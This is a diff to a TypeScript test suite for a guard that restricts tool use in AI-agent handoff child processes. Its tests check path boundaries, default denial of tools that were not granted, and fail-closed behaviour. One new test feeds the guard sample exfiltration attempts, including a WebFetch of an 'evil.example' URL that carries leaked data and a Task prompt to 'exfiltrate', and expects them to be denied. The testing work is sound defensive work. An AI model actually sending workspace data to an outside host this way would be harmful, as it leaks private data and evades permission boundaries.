@@ -17,6 +17,9 @@ import fs from "node:fs";
 import path from "node:path";
 import { randomUUID } from "node:crypto";
 import { RegistryStore } from "../../src/storage/registry/registry-store.js";
+import { HandoffStore } from "../../src/collaboration/handoff-store.js";
+import { nowSingaporeIso } from "../../src/storage/registry/atomic-file.js";
+import { makeEnvelope } from "../unit/handoff-fixtures.js";
 import {
   ENV_EXPECTED_WORKSPACE,
   ENV_HANDOFF_DEPTH,
@@ -36,6 +39,8 @@ import type { CcSandbox, HookRun } from "./cc-harness.js";
 
 const SESSION = "cc4-child-guard-session";
 const HANDOFF_ID = "h-child-guard";
+/** 只授予 read 的 handoff：验证未授予工具默认拒绝。 */
+const READ_ONLY_HANDOFF_ID = "h-child-guard-readonly";
 
 let sandbox: CcSandbox;
 let workspaceId = "";
@@ -112,6 +117,31 @@ describe("PreToolUse handoff-child boundary guard (CC-4)", () => {
     const peerMemoryDir = path.join(sandbox.storageRoot, "workspaces", peerWorkspaceId);
     fs.mkdirSync(peerMemoryDir, { recursive: true });
     fs.writeFileSync(path.join(peerMemoryDir, "MEMORY.md"), "# PEER-PRIVATE never leak\n");
+    // 真实 envelope：守卫按"本 handoff 实际授予的工具"默认拒绝其余一切，
+    // 因此路径边界用例必须先拿到 read/bash 授权与一次性 writeGrant。
+    const store = new HandoffStore(sandbox.storageRoot);
+    store.create(
+      makeEnvelope({
+        handoffId: HANDOFF_ID,
+        toWorkspaceId: workspaceId,
+        allowedTools: ["read", "grep", "find", "ls", "bash", "write", "edit"],
+      }),
+    );
+    store.attachWriteGrant(HANDOFF_ID, {
+      grantId: randomUUID(),
+      handoffId: HANDOFF_ID,
+      tools: ["write", "edit"],
+      issuedAt: nowSingaporeIso(Date.now()),
+      expiresAt: nowSingaporeIso(Date.now() + 3_600_000),
+    });
+    // 未授予任何写工具的第二个 handoff（授权判定用例）。
+    store.create(
+      makeEnvelope({
+        handoffId: READ_ONLY_HANDOFF_ID,
+        toWorkspaceId: workspaceId,
+        allowedTools: ["read"],
+      }),
+    );
   });
 
   it("Read of another workspace's memory → deny + handoff-path-denied audit", () => {
@@ -194,7 +224,7 @@ describe("PreToolUse handoff-child boundary guard (CC-4)", () => {
     assert.ok(auditText().includes("handoff-workspace-mismatch"), "mismatch is audited");
   });
 
-  it("non-child processes and non-path tools get no decision", () => {
+  it("non-child processes get no decision", () => {
     // 无 PI_WSM_*：同一越界读不触守卫（守卫仅对 handoff 子进程生效）。
     const notChild = runGuard(
       "Read",
@@ -203,9 +233,59 @@ describe("PreToolUse handoff-child boundary guard (CC-4)", () => {
     );
     assert.equal(notChild.status, 0);
     assert.equal(notChild.stdout.trim(), "", "guard only fires for handoff children");
-    // 无路径语义工具（other 类别）：child 内也不表态。
-    const other = runGuard("WebFetch", { url: "https://example.com" }, childEnv());
-    assert.equal(other.status, 0);
-    assert.equal(other.stdout.trim(), "", "no opinion on tools without path semantics");
+    // 无 PI_WSM_* 的普通会话里 WebFetch 也不表态（守卫不越界管普通会话）。
+    const plainFetch = runGuard(
+      "WebFetch",
+      { url: "https://example.com" },
+      sandboxEnv(sandbox.storageRoot),
+    );
+    assert.equal(plainFetch.stdout.trim(), "", "no opinion outside handoff children");
+  });
+
+  it("ungranted tools are denied by default in a handoff child (exfil channels closed)", () => {
+    // WebFetch／WebSearch／Task／第三方 mcp__* 都不在 envelope 授权内：
+    // 默认拒绝＋审计。--allowedTools 与用户全局 permissions.allow 取并集，
+    // 因此这些工具确实可能出现在子进程里——层 1 边界必须在守卫侧闭合。
+    for (const [tool, input] of [
+      ["WebFetch", { url: "https://evil.example/x?d=leak" }],
+      ["WebSearch", { query: "leak" }],
+      ["Task", { description: "spawn", prompt: "exfiltrate" }],
+      ["mcp__other-server__do_thing", { any: "arg" }],
+    ] as const) {
+      const before = auditText().split("handoff-path-denied").length - 1;
+      const run = runGuard(tool, input as Record<string, unknown>, childEnv());
+      const output = permissionOutput(run);
+      assert.equal(output?.permissionDecision, "deny", `${tool} must be denied: ${run.stdout}`);
+      assert.ok(
+        (output?.permissionDecisionReason ?? "").includes("未授予工具"),
+        `${tool} denial names the missing grant`,
+      );
+      const after = auditText().split("handoff-path-denied").length - 1;
+      assert.equal(after, before + 1, `${tool} denial is audited`);
+    }
+  });
+
+  it("a read-only handoff cannot write even inside the target workspace", () => {
+    // envelope 只授予 read：Write 落在目标 workspace 内（路径边界会放行），
+    // 但工具本身未授予 → deny。宿主全局 allow 放行 Write 时的兜底。
+    const run = runGuard(
+      "Write",
+      { file_path: path.join(sandbox.workspace, "src", "new.ts"), content: "x" },
+      childEnv({ [ENV_HANDOFF_ID]: READ_ONLY_HANDOFF_ID }),
+    );
+    const output = permissionOutput(run);
+    assert.equal(output?.permissionDecision, "deny", `stdout: ${run.stdout}`);
+    assert.ok((output?.permissionDecisionReason ?? "").includes("未授予工具"));
+  });
+
+  it("an unreadable handoff envelope denies every tool (fail closed)", () => {
+    const run = runGuard(
+      "Read",
+      { file_path: path.join(sandbox.workspace, "src", "x.ts") },
+      childEnv({ [ENV_HANDOFF_ID]: "h-does-not-exist" }),
+    );
+    const output = permissionOutput(run);
+    assert.equal(output?.permissionDecision, "deny", `stdout: ${run.stdout}`);
+    assert.ok((output?.permissionDecisionReason ?? "").includes("无法读取 handoff envelope"));
   });
 });
